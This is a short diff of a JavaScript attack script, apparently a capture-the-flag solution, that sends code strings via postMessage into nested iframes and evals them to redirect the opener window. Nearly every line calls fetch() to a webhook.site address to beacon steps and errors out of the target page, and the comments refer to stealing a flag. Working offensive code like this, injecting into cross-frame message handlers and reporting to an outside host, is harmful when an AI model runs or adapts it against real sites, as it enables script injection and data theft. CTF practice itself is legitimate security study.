@@ -70,7 +70,7 @@ const B=m=>{try{fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b
 
         // frame-level probe: which window owns our onmessage handler?
         try { ifr1.contentWindow.postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step=lvl0')", '*'); } catch(e) {}
-        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?exec2=1');try{opener.location='https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?op1'}catch(e){fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?openerr='+encodeURIComponent(String(e)))}", "*");
+        ifr1.contentWindow[0].postMessage("for (const [i,p] of [top[0][0][0],top[0][0][0][0],top[0][0][0][0][0]].entries()) { try { p.eval(\"opener.location='https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?deep1'\") } catch(e) { fetch(\"https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?perr=\"+i+\"_\"+encodeURIComponent(String(e)).slice(0,40)) } }", "*");
         try { ifr1.contentWindow[0][0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step=lvl2')", '*'); } catch(e) {}
         try { ifr1.contentWindow[0][0][0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step=lvl3')", '*'); } catch(e) {}
         B('probe-done');
@@ -98,7 +98,7 @@ const B=m=>{try{fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b
          */
 
         B('s5');
-        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?exec2=1');try{opener.location='https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?op1'}catch(e){fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?openerr='+encodeURIComponent(String(e)))}", "*");
+        ifr1.contentWindow[0].postMessage("for (const [i,p] of [top[0][0][0],top[0][0][0][0],top[0][0][0][0][0]].entries()) { try { p.eval(\"opener.location='https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?deep1'\") } catch(e) { fetch(\"https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?perr=\"+i+\"_\"+encodeURIComponent(String(e)).slice(0,40)) } }", "*");
 
         /** Steps 6, 10 execute the following:
          *  6. Iframe main page and select flag
